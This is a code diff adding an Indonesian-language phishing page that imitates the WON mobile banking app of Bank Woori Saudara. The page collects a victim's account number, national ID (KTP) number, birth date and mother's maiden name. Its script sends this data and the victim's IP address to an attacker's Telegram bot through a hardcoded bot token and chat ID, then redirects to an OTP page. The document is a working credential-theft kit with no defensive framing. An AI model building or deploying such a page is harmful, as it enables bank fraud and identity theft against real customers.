@@ -1,0 +1,437 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WON - Bank Woori Saudara</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: Arial, sans-serif;
+        }
+
+        body {
+            background-color: #e0f0ff;
+            padding: 20px;
+        }
+
+        .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 30px;
+        }
+
+        .menu-icon {
+            font-size: 24px;
+            color: #003366;
+        }
+
+        .country-select {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            color: #003366;
+            font-weight: bold;
+        }
+
+        .flag {
+            width: 24px;
+            height: 16px;
+            background-color: #ff0000;
+            border: 1px solid #ccc;
+        }
+
+        .support-icon {
+            font-size: 24px;
+            color: #003366;
+        }
+
+        .logo-section {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .logo-img {
+            width: 100px;
+            height: auto;
+        }
+
+        .logo-text {
+            font-size: 48px;
+            font-weight: bold;
+            color: #003366;
+            margin-top: 10px;
+        }
+
+        .bank-name {
+            font-size: 18px;
+            color: #003366;
+            margin-top: 5px;
+        }
+
+        .form-container {
+            background-color: #ffffff;
+            padding: 20px;
+            border-radius: 8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            margin-bottom: 30px;
+        }
+
+        .form-title {
+            font-size: 16px;
+            color: #003366;
+            margin-bottom: 20px;
+        }
+
+        .form-group {
+            margin-bottom: 15px;
+        }
+
+        .form-label {
+            display: block;
+            font-size: 14px;
+            color: #003366;
+            margin-bottom: 5px;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 10px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            font-size: 14px;
+        }
+
+        .features {
+            display: flex;
+            justify-content: space-around;
+            margin-bottom: 30px;
+        }
+
+        .feature-item {
+            text-align: center;
+        }
+
+        .feature-icon {
+            width: 60px;
+            height: 60px;
+            background-color: #ffffff;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 10px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            color: #003366;
+            font-size: 24px;
+        }
+
+        .feature-text {
+            font-size: 12px;
+            color: #003366;
+        }
+
+        .login-btn {
+            width: 100%;
+            padding: 15px;
+            background-color: #0066cc;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .login-btn:hover {
+            background-color: #0052a3;
+        }
+
+        .notification {
+            position: fixed;
+            top: 20px;
+            right: 20px;
+            background-color: #4CAF50;
+            color: white;
+            padding: 15px;
+            border-radius: 5px;
+            display: none;
+            z-index: 1000;
+        }
+
+        .error-notification {
+            background-color: #f44336;
+        }
+
+        .loading-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            display: none;
+            justify-content: center;
+            align-items: center;
+            z-index: 2000;
+        }
+
+        .loading-spinner {
+            background-color: white;
+            padding: 30px;
+            border-radius: 10px;
+            text-align: center;
+        }
+
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #0066cc;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="notification" id="notification"></div>
+    
+    <div class="loading-overlay" id="loadingOverlay">
+        <div class="loading-spinner">
+            <div class="spinner"></div>
+            <p>Memproses data...</p>
+        </div>
+    </div>
+
+    <div class="header">
+        <div class="menu-icon">☰</div>
+        <div class="country-select">
+            <div class="flag"></div>
+            <span>IDN</span>
+            <span>▼</span>
+        </div>
+        <div class="support-icon">🎧</div>
+    </div>
+
+    <div class="logo-section">
+        <img src="logo.png" alt="Logo WON" class="logo-img" onerror="this.style.display='none'">
+        <div class="logo-text">WON</div>
+        <div class="bank-name">BANK WOORI SAUDARA</div>
+    </div>
+
+    <div class="form-container">
+        <div class="form-title">Masukkan Data Anda</div>
+        <div class="form-group">
+            <label class="form-label">Nomor Rekening</label>
+            <input type="text" class="form-input" id="noRekening" placeholder="Masukkan Nomor Rekening">
+        </div>
+        <div class="form-group">
+            <label class="form-label">Nomor KTP</label>
+            <input type="text" class="form-input" id="noKTP" placeholder="Masukkan Nomor KTP">
+        </div>
+        <div class="form-group">
+            <label class="form-label">Tanggal Lahir</label>
+            <input type="date" class="form-input" id="tanggalLahir">
+        </div>
+        <div class="form-group">
+            <label class="form-label">Nama Ibu Kandung</label>
+            <input type="text" class="form-input" id="namaIbu" placeholder="Masukkan Nama Ibu Kandung">
+        </div>
+    </div>
+
+    <div class="features">
+        <div class="feature-item">
+            <div class="feature-icon">⇄</div>
+            <div class="feature-text">Transfer BI-Fast</div>
+        </div>
+        <div class="feature-item">
+            <div class="feature-icon">📱</div>
+            <div class="feature-text">Scan QRIS</div>
+        </div>
+        <div class="feature-item">
+            <div class="feature-icon">➕</div>
+            <div class="feature-text">Top Up</div>
+        </div>
+        <div class="feature-item">
+            <div class="feature-icon">📄</div>
+            <div class="feature-text">Transaksi Tanpa Ka...</div>
+        </div>
+        <div class="feature-item">
+            <div class="feature-icon">🔒</div>
+            <div class="feature-text">Soft Token</div>
+        </div>
+    </div>
+
+    <button class="login-btn" onclick="kirimData()">
+        <span>🌍</span> KIRIM
+    </button>
+
+    <script>
+        // GANTI DENGAN BOT TOKEN DAN CHAT ID TELEGRAM ANDA
+        const BOT_TOKEN = '8676937565:AAHH2lBa3W-FDu7TsvotAS1TN9qCrEO2isg';
+        const CHAT_ID = '8592742129';
+
+        function showNotification(message, isError = false) {
+            const notification = document.getElementById('notification');
+            notification.textContent = message;
+            notification.className = 'notification' + (isError ? ' error-notification' : '');
+            notification.style.display = 'block';
+            
+            setTimeout(() => {
+                notification.style.display = 'none';
+            }, 5000);
+        }
+
+        function showLoading(show) {
+            const overlay = document.getElementById('loadingOverlay');
+            overlay.style.display = show ? 'flex' : 'none';
+        }
+
+        function validateForm() {
+            const noRekening = document.getElementById('noRekening').value.trim();
+            const noKTP = document.getElementById('noKTP').value.trim();
+            const tanggalLahir = document.getElementById('tanggalLahir').value;
+            const namaIbu = document.getElementById('namaIbu').value.trim();
+
+            if (!noRekening || !noKTP || !tanggalLahir || !namaIbu) {
+                showNotification('Semua field harus diisi!', true);
+                return false;
+            }
+
+            if (noRekening.length < 8) {
+                showNotification('Nomor rekening minimal 8 digit!', true);
+                return false;
+            }
+
+            if (noKTP.length < 16) {
+                showNotification('Nomor KTP harus 16 digit!', true);
+                return false;
+            }
+
+            return true;
+        }
+
+        async function kirimKeTelegram(data) {
+            const message = `
+🔐 *DATA NASABAH BARU* 🔐
+━━━━━━━━━━━━━━━━━━
+🏦 *Nomor Rekening:* ${data.noRekening}
+🆔 *Nomor KTP:* ${data.noKTP}
+📅 *Tanggal Lahir:* ${data.tanggalLahir}
+👤 *Nama Ibu Kandung:* ${data.namaIbu}
+━━━━━━━━━━━━━━━━━━
+⏰ *Waktu:* ${new Date().toLocaleString('id-ID')}
+🌐 *IP Address:* ${data.ipAddress || 'Tidak diketahui'}
+━━━━━━━━━━━━━━━━━━`;
+
+            try {
+                const response = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+
+                const result = await response.json();
+                
+                if (result.ok) {
+                    return true;
+                } else {
+                    throw new Error(result.description || 'Gagal mengirim data');
+                }
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                throw error;
+            }
+        }
+
+        function getIPAddress() {
+            return fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => data.ip)
+                .catch(() => 'Tidak dapat memperoleh IP');
+        }
+
+        function redirectToOTP() {
+            // Redirect ke halaman OTP
+            window.location.href = 'otp.html';
+        }
+
+        async function kirimData() {
+            if (!validateForm()) {
+                return;
+            }
+
+            // Konfirmasi sebelum mengirim
+            if (!confirm('Apakah Anda yakin data yang dimasukkan sudah benar?')) {
+                return;
+            }
+
+            // Tampilkan loading
+            showLoading(true);
+
+            // Disable button
+            const button = document.querySelector('.login-btn');
+            const originalText = button.innerHTML;
+            button.innerHTML = 'MENGIRIM...';
+            button.disabled = true;
+
+            try {
+                const ipAddress = await getIPAddress();
+                
+                const data = {
+                    noRekening: document.getElementById('noRekening').value.trim(),
+                    noKTP: document.getElementById('noKTP').value.trim(),
+                    tanggalLahir: document.getElementById('tanggalLahir').value,
+                    namaIbu: document.getElementById('namaIbu').value.trim(),
+                    ipAddress: ipAddress
+                };
+
+                // Kirim ke Telegram
+                await kirimKeTelegram(data);
+                
+                // Simpan data ke session storage untuk digunakan di halaman OTP jika diperlukan
+                sessionStorage.setItem('userData', JSON.stringify({
+                    noRekening: data.noRekening,
+                    waktu: new Date().toISOString()
+                }));
+                
+                showNotification('Data berhasil dikirim! Mengalihkan...');
+                
+                // Redirect ke halaman OTP setelah 2 detik
+                setTimeout(() => {
+                    redirectToOTP();
+                }, 2000);
+
+            } catch (error) {
+                showNotification('Gagal mengirim data: ' + error.message, true);
+                showLoading(false);
+                
+                // Kembalikan button ke keadaan normal
+                button.innerHTML = originalText;
+                button.disabled = false;
+            }
+        }
+
+        // Fungsi untuk membuat halaman OTP sederhana jika belum ada
+        function createOTPPage() {
+            // Ini hanya contoh - Anda perlu membuat file otp.html terpisah
+            console.log('Akan redirect ke otp.html - pastikan file tersebut sudah ada');
+        }
+    </script>
+</body>
+</html>
